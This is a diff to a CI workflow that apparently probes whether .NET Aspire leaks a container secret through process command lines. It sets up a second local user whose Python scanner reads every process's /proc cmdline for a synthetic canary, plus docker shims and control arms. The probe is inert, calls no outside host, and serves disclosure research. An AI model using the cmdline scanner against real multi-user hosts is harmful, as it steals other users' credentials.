@@ -1,5 +1,5 @@
-name: H34 r1 inert container-env argv probe (synthetic canary, loopback only)
-run-name: h34-r1 inert container-env argv probe
+name: H34 r1 inert container-env argv probe v2 (synthetic canary, loopback only)
+run-name: h34-r1 inert container-env argv probe v2
 
 on:
   push:
@@ -53,10 +53,9 @@ jobs:
           echo "=== second local principal (inert throwaway account) ==="
           sudo useradd -m -s /bin/bash h34b 2>/dev/null || true
           id h34b
-          sudo -u h34b mkdir -p /tmp/h34-attack
           echo "=== negative control: second uid has no container-runtime access ==="
           sudo -u h34b "$REAL_DOCKER" ps 2>&1 | head -2
-          echo "SECOND_UID_DOCKER_EXIT=${PIPESTATUS[0]}"
+          echo "SECOND_UID_DOCKER_EXIT=$?"
           echo "=== transparent argv-recording docker shim (execs the real CLI; inert) ==="
           cat > "$ROOT/bin-transparent/docker" <<'SH'
           #!/bin/bash
@@ -64,33 +63,45 @@ jobs:
           exec "$(cat /tmp/h34r1/docker-real.path)" "$@"
           SH
           chmod 755 "$ROOT/bin-transparent/docker"
-          echo "=== hold docker shim (records argv, holds the process open for a cross-uid /proc read; never contacts a daemon) ==="
+          echo "=== hold shim: records argv, and (only for a call carrying the canary env) holds the process open 30s for a cross-uid /proc read; otherwise passes through ==="
           cat > "$ROOT/bin-hold/docker" <<'SH'
           #!/bin/bash
           { printf 'DOCKER_ARGV:'; printf ' %q' "$@"; printf '\n'; } >> /tmp/h34r1/cap/docker-argv-hold.log
-          echo $$ > /tmp/h34r1/cap/hold.pid
-          sleep 30
-          exit 1
+          case " $* " in
+            *"H34_SECRET_CANARY="*)
+              echo $$ > /tmp/h34r1/cap/hold.pid
+              sleep 30
+              exit 1 ;;
+          esac
+          exec "$(cat /tmp/h34r1/docker-real.path)" "$@"
           SH
           chmod 755 "$ROOT/bin-hold/docker"
           echo "=== second-principal /proc cmdline scanner (inert; reads only world-readable cmdline files) ==="
-          cat > /tmp/h34-attack/scan-cmdline.sh <<'SH'
-          #!/bin/bash
-          OUT=/tmp/h34-attack/second-uid-capture.log
-          END=$((SECONDS+150))
-          : > "$OUT"
-          while [ $SECONDS -lt $END ]; do
-            for p in /proc/[0-9]*/cmdline; do
-              if grep -q -a "H34-SECRET-" "$p" 2>/dev/null; then
-                { echo "CAPTURE_PROCFILE=$p"; tr '\0' ' ' < "$p"; echo; } >> "$OUT"
-              fi
-            done
-          done
-          echo "SCAN_DONE" >> "$OUT"
-          SH
-          chmod 755 /tmp/h34-attack/scan-cmdline.sh
-          sudo -u h34b /tmp/h34-attack/scan-cmdline.sh > /tmp/h34-attack/scan.out 2>&1 &
-          echo "SCANNER_PID=$!"
+          sudo -u h34b mkdir -p /tmp/h34-attack
+          cat > /tmp/h34-attack/scan-cmdline.py <<'PY'
+          import glob, os, time
+          out = "/tmp/h34-attack/second-uid-capture.log"
+          end = time.time() + 200
+          hits = set()
+          with open(out, "w") as f:
+              while time.time() < end:
+                  for p in glob.glob("/proc/[0-9]*/cmdline"):
+                      try:
+                          with open(p, "rb") as fh:
+                              b = fh.read()
+                      except Exception:
+                          continue
+                      if b"H34-SECRET-" in b:
+                          key = (p, b[:120])
+                          if key in hits:
+                              continue
+                          hits.add(key)
+                          f.write("CAPTURE_PROCFILE=%s\n" % p)
+                          f.write(b.replace(b"\x00", b" ").decode("utf-8", "replace") + "\n")
+                          f.flush()
+              f.write("SCAN_DONE\n")
+          PY
+          chmod 755 /tmp/h34-attack/scan-cmdline.py
           echo "=== shipped package identity ==="
           find "$HOME/.nuget/packages" -maxdepth 4 -path "*aspire.hosting.orchestration*" -name dcp -type f 2>/dev/null | head -5 | while read -r f; do
             echo "DCP_BIN=$f"; sha256sum "$f" 2>/dev/null
@@ -151,9 +162,8 @@ jobs:
           ( cd "$ROOT/proj" && dotnet build -c Debug --nologo -v q > "$ROOT/build.log" 2>&1 )
           echo "BUILD_EXIT=$?"
           tail -3 "$ROOT/build.log"
-          ( cd "$ROOT/proj" && dotnet list package 2>/dev/null | grep -i aspire )
 
-      - name: "Arm A: product container run as developer while second uid scans /proc cmdline"
+      - name: "Arm A: product container runs as developer while second uid scans /proc cmdline (fresh pull each run)"
         run: |
           set +e
           ROOT=/tmp/h34r1
@@ -163,53 +173,64 @@ jobs:
           export Parameters__appsecret="$SECRET"
           export Parameters__plainparam="$PLAIN"
           echo "SECRET=$SECRET"
-          docker rmi mcr.microsoft.com/azurelinux/base/core:3.0 > /dev/null 2>&1
-          for run in 1 2 3; do
+          sudo -u h34b /tmp/h34-attack/scan-cmdline.py > /tmp/h34-attack/scan.out 2>&1 &
+          SCANNER=$!
+          for run in 1 2; do
             echo "=== product run $run (developer) ==="
-            ( cd "$ROOT/proj" && timeout 180 dotnet exec "$APP" > "$ROOT/run$run.log" 2>&1 ) &
+            docker rmi -f mcr.microsoft.com/azurelinux/base/core:3.0 > /dev/null 2>&1
+            ( cd "$ROOT/proj" && timeout -s KILL 70 dotnet exec "$APP" > "$ROOT/run$run.log" 2>&1 ) &
             APPPID=$!
-            for i in $(seq 1 120); do
+            for i in $(seq 1 60); do
               docker ps --format '{{.Names}}' 2>/dev/null | grep -q '^h34probe' && break
               sleep 1
             done
-            grep -a -h -E "Aspire AppHost version|Login to the dashboard" "$ROOT/run$run.log" | head -2
+            grep -a -h -E "Aspire AppHost version" "$ROOT/run$run.log" | head -1
             docker ps --format 'H34_CONTAINER {{.Names}} {{.Image}} {{.Status}}' 2>/dev/null | head -2
-            sleep 4
-            kill -INT "$APPPID" 2>/dev/null
-            wait "$APPPID" 2>/dev/null
+            echo "=== same-moment process-argv read as developer (mechanism sanity) ==="
+            ps -eo user,pid,args 2>/dev/null | grep -a "H34_SECRET_CANARY=" | grep -v grep | head -2 | cut -c1-500
+            sleep 3
+            kill -KILL "$APPPID" 2>/dev/null
+            pkill -KILL -f "h34r1/proj/bin/Debug/net10.0/apphost" 2>/dev/null
+            sleep 5
             docker rm -f "$(docker ps -aq --filter name=h34probe 2>/dev/null)" > /dev/null 2>&1
             sleep 2
           done
-          echo "=== developer-side receipt: argv the product handed to the container CLI ==="
-          grep -a -o "DOCKER_ARGV: create --name h34probe[^\\n]*" "$ROOT/cap/docker-argv.log" 2>/dev/null | head -2
-          echo "=== cross-uid capture (second uid h34b reading /proc cmdline) ==="
-          sudo -u h34b true
+          wait "$SCANNER" 2>/dev/null
+          echo "=== developer-side receipt: full argv the product handed to the container CLI (first 1800 chars) ==="
+          grep -a -m1 "DOCKER_ARGV: create --name h34probe" "$ROOT/cap/docker-argv.log" 2>/dev/null | cut -c1-1800
+          echo
+          echo "=== cross-uid capture (second uid h34b reading /proc cmdline, 200s window) ==="
           if grep -q -a "$SECRET" /tmp/h34-attack/second-uid-capture.log 2>/dev/null; then
             echo "SECOND_UID_CAPTURED_SECRET=yes"
             grep -a -m2 "CAPTURE_PROCFILE" /tmp/h34-attack/second-uid-capture.log
-            grep -a -m1 "H34_SECRET_CANARY" /tmp/h34-attack/second-uid-capture.log | head -c 1200
+            grep -a -m1 "H34_SECRET_CANARY" /tmp/h34-attack/second-uid-capture.log | cut -c1-1500
             echo
           else
             echo "SECOND_UID_CAPTURED_SECRET=no"
             echo "CAPTURE_LINES=$(wc -l < /tmp/h34-attack/second-uid-capture.log 2>/dev/null)"
           fi
+          echo "=== second-uid copy of capture file ownership ==="
+          ls -l /tmp/h34-attack/second-uid-capture.log 2>/dev/null
+          stat -c 'CAPOWN %U:%G' /tmp/h34-attack/second-uid-capture.log 2>/dev/null
 
-      - name: "Arm B: kernel-level cross-uid readability of the exact product-shaped argv (hold shim, inert)"
+      - name: "Arm B: kernel-level cross-uid readability of the exact product-shaped argv (instrumented hold, inert)"
         run: |
           set +e
           ROOT=/tmp/h34r1
           . "$ROOT/canary.env"
           APP="$ROOT/proj/bin/Debug/net10.0/apphost.dll"
           rm -f "$ROOT/cap/hold.pid" "$ROOT/cap/docker-argv-hold.log"
-          ( cd "$ROOT/proj" && env PATH="$ROOT/bin-hold:$PATH" Parameters__appsecret="$SECRET" Parameters__plainparam="$PLAIN" H34MODE=container timeout 120 dotnet exec "$APP" > "$ROOT/runB.log" 2>&1 ) &
+          ( cd "$ROOT/proj" && env PATH="$ROOT/bin-hold:$PATH" Parameters__appsecret="$SECRET" Parameters__plainparam="$PLAIN" H34MODE=container timeout -s KILL 100 dotnet exec "$APP" > "$ROOT/runB.log" 2>&1 ) &
           APPPID=$!
-          for i in $(seq 1 60); do [ -s "$ROOT/cap/hold.pid" ] && break; sleep 1; done
+          for i in $(seq 1 70); do [ -s "$ROOT/cap/hold.pid" ] && break; sleep 1; done
           HPID=$(cat "$ROOT/cap/hold.pid" 2>/dev/null)
           echo "HOLD_PID=$HPID"
-          echo "=== argv recorded by the product's container CLI call (developer side) ==="
-          grep -a -o "DOCKER_ARGV:.*" "$ROOT/cap/docker-argv-hold.log" 2>/dev/null | head -c 1600
+          echo "=== argv recorded by the product's container CLI call (developer side, full) ==="
+          grep -a -m1 "DOCKER_ARGV:.*H34_SECRET_CANARY" "$ROOT/cap/docker-argv-hold.log" 2>/dev/null | cut -c1-1800
           echo
-          if [ -n "$HPID" ]; then
+          if [ -n "$HPID" ] && [ -d "/proc/$HPID" ]; then
+            echo "HOLD_PROC_ALIVE=yes"
+            stat -c 'HOLD_PROC_OWNER %U' "/proc/$HPID" 2>/dev/null
             echo "=== second uid h34b reads /proc/$HPID/cmdline (world-readable) ==="
             sudo -u h34b sh -c "tr '\0' ' ' < /proc/$HPID/cmdline" > /tmp/h34-attack/hold-cmdline-read.txt 2>&1
             echo "SECOND_UID_READ_EXIT=$?"
@@ -218,11 +239,12 @@ jobs:
             else
               echo "SECOND_UID_PROC_CMDLINE_HAS_SECRET=no"
             fi
-            head -c 1200 /tmp/h34-attack/hold-cmdline-read.txt
+            head -c 1500 /tmp/h34-attack/hold-cmdline-read.txt
             echo
             echo "=== contrast: second uid reads /proc/$HPID/environ (owner-only) ==="
-            sudo -u h34b sh -c "tr '\0' '\n' < /proc/$HPID/environ" 2>&1 | head -2
+            sudo -u h34b sh -c "tr '\0' '\n' < /proc/$HPID/environ" > /tmp/h34-attack/hold-environ-read.txt 2>&1
             echo "SECOND_UID_ENVIRON_EXIT=$?"
+            head -2 /tmp/h34-attack/hold-environ-read.txt
             echo "=== contrast: second uid reads the DCP session kubeconfig (owner-only) ==="
             KC=$(ls /tmp/aspire-dcp*/kubeconfig 2>/dev/null | head -1)
             echo "DCP_KUBECONFIG=$KC"
@@ -230,13 +252,14 @@ jobs:
             sudo -u h34b cat "$KC" > /dev/null 2>/tmp/h34-attack/kubeconfig-err.txt
             echo "SECOND_UID_KUBECONFIG_EXIT=$?"
             head -1 /tmp/h34-attack/kubeconfig-err.txt
+          else
+            echo "HOLD_PROC_ALIVE=no"
           fi
-          kill -INT "$APPPID" 2>/dev/null
-          sleep 2
-          pkill -f "h34r1/proj/bin/Debug/net10.0/apphost" 2>/dev/null
-          sleep 2
+          kill -KILL "$APPPID" 2>/dev/null
+          pkill -KILL -f "h34r1/proj/bin/Debug/net10.0/apphost" 2>/dev/null
+          sleep 3
 
-      - name: "Arm C/D: sibling executable resource and no-env container controls (second uid scan)"
+      - name: "Arm C/D: sibling executable resource and no-env container controls"
         run: |
           set +e
           ROOT=/tmp/h34r1
@@ -245,38 +268,32 @@ jobs:
           export PATH="$ROOT/bin-transparent:$PATH"
           export Parameters__appsecret="$SECRET"
           export Parameters__plainparam="$PLAIN"
-          sudo -u h34b /tmp/h34-attack/scan-cmdline.sh > /tmp/h34-attack/scan2.out 2>&1 &
-          sleep 1
+          sudo -u h34b /tmp/h34-attack/scan-cmdline.py > /tmp/h34-attack/scan2.out 2>&1 &
+          SCANNER=$!
           echo "=== C: sibling executable resource with the same secret env (one factor: resource type) ==="
-          ( cd "$ROOT/proj" && H34MODE=executable timeout 90 dotnet exec "$APP" > "$ROOT/runC.log" 2>&1 ) &
+          ( cd "$ROOT/proj" && H34MODE=executable timeout -s KILL 45 dotnet exec "$APP" > "$ROOT/runC.log" 2>&1 ) &
           APPPID=$!
-          sleep 25
-          ps -eo user,pid,args | grep -a "sleep 240" | grep -v grep | head -3
-          grep -a -h -E "Aspire AppHost version" "$ROOT/runC.log" | head -1
-          kill -INT "$APPPID" 2>/dev/null
-          wait "$APPPID" 2>/dev/null
-          pkill -f "sleep 240" 2>/dev/null
-          sleep 2
+          sleep 28
+          ps -eo user,pid,args 2>/dev/null | grep -a "sleep 240" | grep -v grep | head -2 | cut -c1-400
           echo "=== D: container resource without the secret env (benign baseline) ==="
-          ( cd "$ROOT/proj" && H34MODE=container-noenv timeout 120 dotnet exec "$APP" > "$ROOT/runD.log" 2>&1 ) &
-          APPPID=$!
-          for i in $(seq 1 90); do docker ps --format '{{.Names}}' 2>/dev/null | grep -q '^h34probe' && break; sleep 1; done
-          docker ps --format 'H34_CONTAINER {{.Names}}' 2>/dev/null | head -1
+          ( cd "$ROOT/proj" && H34MODE=container-noenv timeout -s KILL 60 dotnet exec "$APP" > "$ROOT/runD.log" 2>&1 ) &
+          APPPID2=$!
+          for i in $(seq 1 50); do docker ps --format '{{.Names}}' 2>/dev/null | grep -q '^h34probe' && break; sleep 1; done
+          docker ps --format 'H34_CONTAINER_D {{.Names}}' 2>/dev/null | head -1
           sleep 3
-          kill -INT "$APPPID" 2>/dev/null
-          wait "$APPPID" 2>/dev/null
-          docker rm -f "$(docker ps -aq --filter name=h34probe 2>/dev/null)" > /dev/null 2>&1
-          wait 2>/dev/null
-          echo "=== second-uid captures in arms C/D window (expect none) ==="
+          kill -KILL "$APPPID" "$APPPID2" 2>/dev/null
+          pkill -KILL -f "h34r1/proj/bin/Debug/net10.0/apphost" 2>/dev/null
+          sleep 3
+          wait "$SCANNER" 2>/dev/null
           if grep -q -a "H34-SECRET-" /tmp/h34-attack/second-uid-capture.log 2>/dev/null; then
             echo "C_D_SECRET_CAPTURED=yes"
           else
             echo "C_D_SECRET_CAPTURED=no"
           fi
-          echo "=== developer-side argv log: container-noenv create line (no secret expected) ==="
-          grep -a -o "DOCKER_ARGV: create --name h34probe[^\\n]*" "$ROOT/cap/docker-argv.log" 2>/dev/null | tail -1 | head -c 800
+          echo "=== developer-side argv log: container-noenv create line (no env expected) ==="
+          grep -a -m1 "DOCKER_ARGV: create --name h34probe" "$ROOT/cap/docker-argv.log" 2>/dev/null | cut -c1-600
           echo
-          echo "=== residual processes / containers ==="
+          echo "=== residual containers / processes ==="
           docker ps -a --format '{{.Names}} {{.Status}}' 2>/dev/null | head -3
           pgrep -af "aspire-dcp|h34r1/proj" 2>/dev/null | head -5
           echo "PROBE_DONE_UTC=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
